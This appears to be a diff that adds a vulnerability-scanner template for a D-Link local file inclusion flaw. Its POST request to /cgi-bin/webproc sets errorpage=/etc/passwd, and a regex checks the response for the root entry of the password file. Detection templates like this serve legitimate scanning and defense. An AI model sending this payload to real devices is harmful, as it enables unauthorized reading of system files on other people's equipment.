@@ -1,0 +1,32 @@
+id: dlink-file-read
+name: D-Link - Local File Inclusion
+author: dhiyaneshDK
+severity: high
+description: D-Link is vulnerable to local file inclusion.
+tags:
+- dlink
+- lfi
+- misconfig
+- vuln
+- nuclei
+references:
+- https://suid.ch/research/DAP-2020_Preauth_RCE_Chain.html
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- method: POST
+  path:
+  - /cgi-bin/webproc
+  body: errorpage=/etc/passwd&obj-action=auth&:action=login
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
